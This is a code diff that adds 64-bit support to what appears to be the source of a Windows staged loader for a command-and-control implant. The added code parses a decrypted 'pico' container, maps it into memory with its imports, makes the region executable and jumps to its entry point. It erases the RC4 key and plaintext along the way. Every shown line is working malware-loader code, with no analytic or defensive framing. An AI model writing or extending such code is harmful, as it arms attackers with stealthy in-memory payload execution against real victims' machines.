@@ -28,6 +28,7 @@
 #include "api.h"
 #include "config.h"
 #include "ntsys.h"
+#include "pico_container.h"
 #include "stage_data.h"
 #include "util/rc4.h"
 #include "winapi.h"
@@ -107,6 +108,48 @@ static int self_protect_rx(void *base, size_t size) {
   }
 }
 
+#if defined(_WIN64)
+static void *self_prepare_pico(const unsigned char *blob, size_t blob_len,
+                               const pico_header *pico,
+                               size_t *code_alloc_out) {
+  SYSTEM_INFO si;
+  pico_import_ops ops;
+  void *image;
+  uint8_t *data;
+  size_t page;
+  size_t code_len;
+  size_t code_alloc;
+  size_t data_len;
+  size_t total;
+
+  if (wl_pico_import_ops(&ops) != 0)
+    return NULL;
+  GetSystemInfo(&si);
+  page = si.dwPageSize != 0 ? (size_t)si.dwPageSize : 4096u;
+  code_len = (size_t)pico->code_length;
+  if (code_len > SIZE_MAX - (page - 1))
+    return NULL;
+  code_alloc = ((code_len + page - 1) / page) * page;
+  data_len = pico->data_length > 0 ? (size_t)pico->data_length : 1;
+  if (code_alloc == 0 || code_alloc > SIZE_MAX - data_len)
+    return NULL;
+  total = code_alloc + data_len;
+  image = self_alloc(total);
+  if (image == NULL)
+    return NULL;
+  SecureZeroMemory(image, total);
+  data = (uint8_t *)image + code_alloc;
+  if (pico_container_apply(blob, blob_len, (uint8_t *)image, code_len, data,
+                           (size_t)pico->data_length, &ops) != 0) {
+    c2_win_free(image);
+    return NULL;
+  }
+  *code_alloc_out = code_alloc;
+  return image;
+}
+
+#endif
+
 static int run_payload(void) {
   const size_t key_len =
       (size_t)(staged_loader_key_end - staged_loader_key_start);
@@ -145,6 +188,35 @@ static int run_payload(void) {
   c2_win_free(cipher);
 #endif
   erase_bytes(staged_loader_key_start, key_len);
+#if defined(_WIN64)
+  {
+    pico_header pico;
+    const int is_pico = pico_container_parse(plain, plain_len, &pico);
+    if (!is_pico && pico_container_looks_like(plain, plain_len)) {
+      SecureZeroMemory(plain, plain_len);
+      free(plain);
+      return 1;
+    }
+    if (is_pico) {
+      size_t code_alloc = 0;
+      image = self_prepare_pico(plain, plain_len, &pico, &code_alloc);
+      SecureZeroMemory(plain, plain_len);
+      free(plain);
+      if (image == NULL) {
+        return 1;
+      }
+      if (!self_protect_rx(image, code_alloc)) {
+        c2_win_free(image);
+        return 1;
+      }
+      FlushInstructionCache(GetCurrentProcess(), image,
+                            (size_t)pico.code_length);
+      ((void(WINAPI *)(void *))((uint8_t *)image + pico.entry_address))(NULL);
+      Sleep(INFINITE);
+      return 0;
+    }
+  }
+#endif
   image = self_alloc(plain_len);
   if (image == NULL) {
     SecureZeroMemory(plain, plain_len);
